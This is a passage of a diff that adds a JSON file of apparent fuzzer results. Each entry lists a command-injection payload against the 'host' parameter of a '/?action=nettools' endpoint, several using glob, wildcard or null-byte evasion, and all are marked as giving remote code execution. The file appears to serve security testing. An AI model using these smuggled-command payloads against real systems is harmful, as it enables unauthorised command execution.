+    "parent_payload": "127.0.0.1\nid",
+    "generation": 6,
+    "discovery_time": 1775320214.955025
+  },
+  {
+    "payload": "\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "\nid",
+    "generation": 6,
+    "discovery_time": 1775320215.0378802
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "\nid",
+    "generation": 6,
+    "discovery_time": 1775320215.0675359
+  },
+  {
+    "payload": "\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "\nid",
+    "generation": 6,
+    "discovery_time": 1775320215.193495
+  },
+  {
+    "payload": "/b[i]n/id",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "\nid",
+    "generation": 6,
+    "discovery_time": 1775320215.2236779
+  },
+  {
+    "payload": "127.0.0.%001\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "null_byte"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 6,
+    "discovery_time": 1775320215.2527082
+  }
+]
